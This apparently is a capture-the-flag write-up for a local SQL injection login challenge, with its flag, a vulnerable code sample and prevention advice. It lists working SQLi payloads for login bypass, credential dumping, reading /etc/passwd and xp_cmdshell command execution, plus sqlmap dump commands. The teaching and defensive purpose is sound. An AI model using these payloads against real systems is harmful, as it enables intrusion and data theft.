@@ -1,0 +1,272 @@
+# Weasel SQL Injection Login - Writeup
+
+## Challenge Overview
+An admin login portal with a SQL injection vulnerability that allows authentication bypass.
+
+## Vulnerability
+SQL Injection in the login form - user input is concatenated directly into SQL queries without sanitization.
+
+## Solution
+
+### Method 1: Classic OR Injection
+
+1. Visit http://localhost:3403
+2. In the **username** field, enter: `' OR '1'='1`
+3. In the **password** field, enter: `anything`
+4. Click Login
+5. Flag is displayed!
+
+### Method 2: Comment-Based Injection
+
+1. **Username:** `admin'--`
+2. **Password:** `anything`
+
+The `--` comments out the rest of the query, bypassing the password check.
+
+### Method 3: Alternative OR Injection
+
+1. **Username:** `' OR 1=1--`
+2. **Password:** `anything`
+
+## Flag
+```
+42BCN{sql_injection_owns_authentication}
+```
+
+## Technical Explanation
+
+### Vulnerable Code Pattern
+```python
+username = request.form['username']
+password = request.form['password']
+
+# VULNERABLE!
+query = f"SELECT * FROM users WHERE username='{username}' AND password='{password}'"
+cursor.execute(query)
+```
+
+### How It Works
+
+**Normal Query:**
+```sql
+SELECT * FROM users WHERE username='admin' AND password='correctpass'
+```
+Result: Returns admin user if password matches
+
+**Injected Query:**
+```sql
+SELECT * FROM users WHERE username='' OR '1'='1' AND password='anything'
+```
+Result: Always returns rows because `'1'='1'` is always true
+
+### SQL Logic Breakdown
+
+Original intention:
+```
+username = 'admin' AND password = 'secret'
+```
+
+After injection:
+```
+username = '' OR '1'='1' AND password = 'anything'
+```
+
+Due to operator precedence (AND before OR):
+```
+(username = '') OR ('1'='1' AND password = 'anything')
+```
+
+Since `'1'='1'` is always true, the query returns results.
+
+## Common SQLi Payloads
+
+### Authentication Bypass
+```sql
+' OR '1'='1
+' OR 1=1--
+' OR '1'='1'--
+' OR 1=1#
+admin'--
+admin'#
+') OR ('1'='1
+' OR ''='
+```
+
+### Explanation of Components
+
+- `'` - Closes the original string
+- `OR` - Logical OR operator
+- `'1'='1'` - Always true condition
+- `--` - SQL comment (ignores rest of query)
+- `#` - MySQL comment
+- `)` - Closes parenthesis if query uses them
+
+## Real-World Impact
+
+### What Attackers Can Do
+
+1. **Authentication Bypass** (as demonstrated)
+2. **Data Exfiltration:**
+   ```sql
+   ' UNION SELECT username, password FROM users--
+   ```
+3. **Database Enumeration:**
+   ```sql
+   ' UNION SELECT table_name, NULL FROM information_schema.tables--
+   ```
+4. **File Reading (MySQL):**
+   ```sql
+   ' UNION SELECT LOAD_FILE('/etc/passwd'), NULL--
+   ```
+5. **Command Execution (if permissions allow):**
+   ```sql
+   '; EXEC xp_cmdshell('whoami')--
+   ```
+
+## Prevention
+
+### 1. Parameterized Queries (Prepared Statements)
+
+**Python (Flask + SQLite):**
+```python
+cursor.execute(
+    "SELECT * FROM users WHERE username=? AND password=?",
+    (username, password)
+)
+```
+
+**Python (Flask + MySQL):**
+```python
+cursor.execute(
+    "SELECT * FROM users WHERE username=%s AND password=%s",
+    (username, password)
+)
+```
+
+**Python (SQLAlchemy ORM):**
+```python
+user = User.query.filter_by(username=username, password=password).first()
+```
+
+### 2. Input Validation
+
+```python
+import re
+
+def is_valid_username(username):
+    # Only allow alphanumeric and underscore
+    return re.match(r'^[a-zA-Z0-9_]+$', username) is not None
+
+if not is_valid_username(username):
+    return "Invalid username format"
+```
+
+### 3. Principle of Least Privilege
+
+```sql
+-- Don't give web app user these permissions:
+REVOKE DROP, CREATE, ALTER ON database.* FROM 'webapp_user'@'localhost';
+
+-- Only grant what's needed:
+GRANT SELECT, INSERT, UPDATE ON database.users TO 'webapp_user'@'localhost';
+```
+
+### 4. Web Application Firewall (WAF)
+
+Configure WAF rules to detect SQLi patterns:
+- `' OR 1=1`
+- `UNION SELECT`
+- SQL keywords in unusual places
+
+### 5. Escaping (Not Recommended)
+
+```python
+import MySQLdb
+
+username = MySQLdb.escape_string(username)
+# Still vulnerable to some attacks - use prepared statements instead!
+```
+
+## Detection & Testing
+
+### Manual Testing Checklist
+
+1. Try single quote: `'`
+2. Try SQL comment: `--` or `#`
+3. Try OR condition: `' OR '1'='1`
+4. Try UNION: `' UNION SELECT NULL--`
+5. Check error messages for database info
+6. Try time-based: `' OR SLEEP(5)--`
+
+### Automated Tools
+
+- **sqlmap:** Automated SQL injection tool
+  ```bash
+  sqlmap -u "http://localhost:3403/login" --data="username=admin&password=test"
+  ```
+- **Burp Suite:** Intercept and modify requests
+- **OWASP ZAP:** Web application security scanner
+
+### SQLMap Example
+
+```bash
+# Test login form
+sqlmap -u "http://localhost:3403/login" \
+  --data="username=admin&password=test" \
+  --level=5 --risk=3 \
+  --dump
+
+# Dump database
+sqlmap -u "http://localhost:3403/login" \
+  --data="username=admin&password=test" \
+  --dump-all
+```
+
+## Types of SQL Injection
+
+### 1. Classic/In-band SQLi
+Direct results in response (as demonstrated here)
+
+### 2. Blind SQLi
+No direct output, must infer from behavior:
+```sql
+' AND (SELECT COUNT(*) FROM users) > 5--
+```
+
+### 3. Time-based Blind SQLi
+Use delays to infer information:
+```sql
+' AND IF(1=1, SLEEP(5), 0)--
+```
+
+### 4. Union-based SQLi
+Combine results from multiple queries:
+```sql
+' UNION SELECT username, password FROM admin--
+```
+
+### 5. Error-based SQLi
+Trigger errors to extract information:
+```sql
+' AND 1=CONVERT(int, (SELECT @@version))--
+```
+
+## Defense in Depth
+
+Apply multiple layers:
+
+1. **Code Level:** Prepared statements
+2. **Validation:** Input sanitization
+3. **Database:** Least privilege
+4. **Network:** WAF rules
+5. **Monitoring:** Log suspicious patterns
+6. **Education:** Train developers
+
+## OWASP Top 10
+
+SQL Injection is **#3** in OWASP Top 10 (2021):
+- A03:2021 – Injection
+
+Related categories:
+- A01:2021 – Broken Access Control
+- A07:2021 – Identification and Authentication Failures
